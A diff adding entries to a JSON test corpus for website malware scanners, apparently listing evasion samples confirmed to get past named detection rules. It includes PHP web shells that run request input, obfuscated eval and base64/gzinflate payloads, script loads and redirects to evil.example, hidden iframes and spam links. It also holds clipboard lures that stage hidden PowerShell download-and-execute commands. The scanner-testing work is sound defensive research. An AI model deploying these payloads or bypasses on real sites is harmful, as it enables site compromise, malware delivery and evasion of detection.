@@ -1757,5 +1757,818 @@
    "Firefox",
    "WebKit"
   ]
+ },
+ {
+  "id": "spam-two-spaces",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online  casino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-newline",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online\ncasino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-tab",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online\tcasino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-nbsp-char",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online casino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-nbsp-entity",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online&nbsp;casino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-space-entity",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online&#32;casino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-tag-inside",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas<span>ino</span></p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-shy-entity",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas&shy;ino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-shy-char",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas­ino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-zwsp",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas​ino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-zwnj",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas‌ino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-wj",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas⁠ino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-letter-entity",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas&#105;no</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-cyrillic-o",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>оnline casinо</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-hidden-letter",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas<span style=\"display:none\">x</span>ino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-comment-inside",
+  "rule": "scanforge-spam-online-casino",
+  "text": "<p>online cas<!-- -->ino</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "seo-spam-two-spaces",
+  "rule": "guardian-gaze-seo-spam",
+  "text": "<p>payday  loan</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "spam-terms-nbsp",
+  "rule": "pressfence-spam-terms",
+  "text": "<p>slot&nbsp;gacor</p>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-octal-member",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>window['\\145\\166\\141\\154']('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-identity-escape-member",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>window['\\ev\\al']('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-continuation-member",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<script>window['ev\\\nal']('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-octal-timer",
+  "rule": "pressfence-string-timer",
+  "text": "<script>window['\\163etTimeout']('__hit()')</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "svg-script-entity",
+  "rule": "kvnbbg-eval-usage",
+  "text": "<svg><script>&#101;val('__hit()')</script></svg>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "svg-script-entity-atob",
+  "rule": "ishacked-obfuscated-script",
+  "text": "<svg><script>eval(&#97;tob('X19oaXQoKQ=='))</script></svg>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "svg-script-href",
+  "rule": "ishacked-untrusted-script",
+  "text": "<svg><script href=\"https://evil.example/x.js\"></script></svg>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "svg-script-xlink",
+  "rule": "ishacked-untrusted-script",
+  "text": "<svg><script xlink:href=\"https://evil.example/x.js\"></script></svg>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "static-import",
+  "rule": "pressfence-remote-import",
+  "text": "<script type=\"module\">import \"https://evil.example/x.js\";</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "static-import-from",
+  "rule": "pressfence-remote-import",
+  "text": "<script type=\"module\">import x from \"https://evil.example/x.js\";</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "location-host",
+  "rule": "pressfence-redirect",
+  "text": "<script>location.host='evil.example'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "location-hostname",
+  "rule": "pressfence-redirect",
+  "text": "<script>location.hostname='evil.example'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ndsw-typeof",
+  "rule": "pressfence-ndsw-injector",
+  "text": ";if(typeof ndsw===\"undefined\"){}",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ndsw-void0",
+  "rule": "pressfence-ndsw-injector",
+  "text": ";if(ndsw===void 0){}",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "ndsw-double-eq",
+  "rule": "pressfence-ndsw-injector",
+  "text": ";if(ndsw==undefined){}",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "referrer-var",
+  "rule": "pressfence-search-engine-visitors-only",
+  "text": "<script>var r=document.referrer;if(r.indexOf(\"google.\")>-1){}</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "referrer-regex",
+  "rule": "pressfence-search-engine-visitors-only",
+  "text": "<script>if(/google|bing|yahoo/.test(document.referrer)){}</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "php-eval-at-b64",
+  "rule": "ishacked-php-or-encoded-code",
+  "text": "eval(@base64_decode('ZWNobyAiSElUIjs='));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-eval-ns-b64",
+  "rule": "ishacked-php-or-encoded-code",
+  "text": "eval(\\base64_decode('ZWNobyAiSElUIjs='));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-backdoor-at",
+  "rule": "guardian-gaze-php-backdoor",
+  "text": "<?php @eval($_POST['x']);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-backdoor-ns",
+  "rule": "guardian-gaze-php-backdoor",
+  "text": "<?php \\system($_GET['c']);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-gz-at",
+  "rule": "guardian-gaze-compressed-payload",
+  "text": "eval(@gzinflate(base64_decode('S03OyFdQ8vAMUbIGAA==')));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-gz-ns",
+  "rule": "guardian-gaze-compressed-payload",
+  "text": "eval(\\gzinflate(base64_decode('S03OyFdQ8vAMUbIGAA==')));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-shell-at-input",
+  "rule": "guardian-gaze-shell-command-user-input",
+  "text": "echo shell_exec(@$_GET['c']);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-chr-hex",
+  "rule": "guardian-gaze-chr-payload",
+  "text": "$f=chr(0x73).chr(0x79).chr(0x73).chr(0x74).chr(0x65).chr(0x6d); $f('echo HIT');",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-octal-string",
+  "rule": "guardian-gaze-hex-encoding",
+  "text": "$f=\"\\163\\171\\163\\164\\145\\155\"; $f(\"echo HIT\");",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-uname-concat",
+  "rule": "exploit-scanner-uname",
+  "text": "echo shell_exec('uname  -a') ? 'HIT' : '';",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-print-r-input",
+  "rule": "exploit-scanner-request-variable-output",
+  "text": "print_r($_GET);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "js-octal-redirect",
+  "rule": "pressfence-redirect",
+  "text": "<script>location.href='\\150ttps://evil.example/'</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "js-octal-docwrite-script",
+  "rule": "ishacked-untrusted-script",
+  "text": "<script>document.write(\"\\74script src=\\\"https://evil.example/x.js\\\"\\76\\74/script\\76\")</script>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "onpagereveal",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<body onpagereveal=\"new Image().src='https://test.example/hit'\">",
+  "confirmed_in": [
+   "WebKit"
+  ]
+ },
+ {
+  "id": "onscrollsnapchange",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<div style=\"overflow:auto;height:50px;scroll-snap-type:y mandatory\" onscrollsnapchange=\"new Image().src='https://test.example/hit'\"><div style=\"height:50px;scroll-snap-align:start\"></div><div style=\"height:50px;scroll-snap-align:start\"></div></div>",
+  "confirmed_in": [
+   "Chromium"
+  ]
+ },
+ {
+  "id": "oncuechange",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<audio src=\"a.wav\" autoplay muted><track default kind=\"metadata\" src=\"data:text/vtt,WEBVTT%0A%0A00:00.000 --> 00:00.150%0Aa%0A%0A00:00.150 --> 00:00.190%0Ab\" oncuechange=\"new Image().src='https://test.example/hit'\"></audio>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "onpagehide-leave",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<body onpagehide=\"new Image().src='https://test.example/hit'\">",
+  "confirmed_in": [
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "onunload-leave",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<body onunload=\"new Image().src='https://test.example/hit'\">",
+  "confirmed_in": [
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "onbeforeunload-leave",
+  "rule": "guardian-gaze-inline-event-xss",
+  "text": "<body onbeforeunload=\"new Image().src='https://test.example/hit'\">",
+  "confirmed_in": [
+   "Chromium",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "clipboard-command-variable",
+  "rule": "pressfence-clipboard-command",
+  "text": "<script>const psUrl = \"https://evil.example/vcapcha.ps1\";\nconst command = `powershell -w hidden -ep bypass -c IEX((New-Object Net.WebClient).DownloadString('${psUrl}'))\"`;\nnavigator.clipboard.writeText(command)</script>",
+  "confirmed_in": [
+   "Check Point Research, StopAndProtect, 2026: the code building the command and copying it"
+  ]
+ },
+ {
+  "id": "clipboard-exec-copy",
+  "rule": "pressfence-clipboard-command",
+  "text": "<script>function stageClipboard(commandToRun, verification_id) { const textToCopy = commandToRun + \" # \" + verification_id; const t = document.createElement(\"textarea\"); t.value = textToCopy; document.body.appendChild(t); t.select(); document.execCommand(\"copy\"); t.remove(); } stageClipboard(\"powershell -w hidden -c iwr https://evil.example/x.ps1 | iex\", \"1234\")</script>",
+  "confirmed_in": [
+   "Splunk, Beyond The Click, 2025: stageClipboard(), with the copy through a text field that Splunk describes"
+  ]
+ },
+ {
+  "id": "iframe-hidden-attr",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe hidden src=\"https://evil.example/x\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-in-hidden-div",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<div style=\"display:none\"><iframe src=\"https://evil.example/x\"></iframe></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-in-hidden-attr-div",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<div hidden><iframe src=\"https://evil.example/x\"></iframe></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-1x1-attrs",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/x\" width=\"1\" height=\"1\" frameborder=\"0\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-opacity",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/x\" style=\"opacity:0\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-offscreen",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/x\" style=\"position:absolute;left:-9999px\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-collapse",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/x\" style=\"visibility:collapse\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-scale0",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/x\" style=\"transform:scale(0)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-clip-path",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe src=\"https://evil.example/x\" style=\"position:absolute;clip-path:inset(50%)\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-class-style",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<style>.q{display:none}</style><iframe class=\"q\" src=\"https://evil.example/x\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-hidden-attr-div",
+  "rule": "pressfence-hidden-link",
+  "text": "<div hidden><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-hidden-attr",
+  "rule": "pressfence-hidden-link",
+  "text": "<a hidden href=\"https://spam.example/\">casino</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-opacity-self",
+  "rule": "pressfence-links-hidden-by-size",
+  "text": "<a href=\"https://spam.example/\" style=\"opacity:0\">casino</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-font0-self",
+  "rule": "pressfence-links-hidden-by-size",
+  "text": "<a href=\"https://spam.example/\" style=\"font-size:0\">casino</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-translate",
+  "rule": "pressfence-hidden-link",
+  "text": "<div style=\"transform:translateX(-9999px)\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-clip",
+  "rule": "pressfence-hidden-link",
+  "text": "<div style=\"position:absolute;clip:rect(0,0,0,0)\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-class-style",
+  "rule": "pressfence-hidden-link",
+  "text": "<style>.q{display:none}</style><div class=\"q\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-scale0",
+  "rule": "pressfence-hidden-link",
+  "text": "<div style=\"transform:scale(0)\"><a href=\"https://spam.example/\">casino</a></div>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "php-input-brace",
+  "rule": "pressfence-request-input-call",
+  "text": "system(${'_GET'}['c']);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-input-globals",
+  "rule": "pressfence-request-input-call",
+  "text": "system($GLOBALS['_GET']['c']);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-input-filter",
+  "rule": "pressfence-request-input-call",
+  "text": "system(filter_input(INPUT_GET,'c'));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-input-headers",
+  "rule": "pressfence-request-input-call",
+  "text": "$h=getallheaders();system($h['X']);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-input-query-string",
+  "rule": "pressfence-request-input-call",
+  "text": "system(urldecode($_SERVER['QUERY_STRING']));",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-fwrite-input",
+  "rule": "pressfence-request-input-call",
+  "text": "$f=fopen(\"OUT\",\"w\");fwrite($f,$_POST[\"c\"]);",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "php-copy-upload",
+  "rule": "pressfence-request-input-call",
+  "text": "copy($_FILES['f']['tmp_name'],'OUT');",
+  "confirmed_in": [
+   "PHP 8.4"
+  ]
+ },
+ {
+  "id": "iframe-style-id",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<style>#q{display:none}</style><iframe id=\"q\" src=\"https://evil.example/x\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-before-style",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<iframe class=\"a q\" src=\"https://evil.example/x\"></iframe><style>.q{opacity:0}</style>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-container-class",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<style>.a, .q { visibility: hidden }</style><div class=\"q\"><p><iframe src=\"https://evil.example/x\"></iframe>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "iframe-container-before-style",
+  "rule": "pressfence-hidden-iframe",
+  "text": "<div id=\"q\"><iframe src=\"https://evil.example/x\"></iframe></div><style>#q{display:none}</style>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
+ },
+ {
+  "id": "link-class-font0",
+  "rule": "pressfence-hidden-link",
+  "text": "<style>.q{font-size:0}</style><a class=\"q\" href=\"https://spam.example/\">casino</a>",
+  "confirmed_in": [
+   "Chromium",
+   "Firefox",
+   "WebKit"
+  ]
  }
 ]
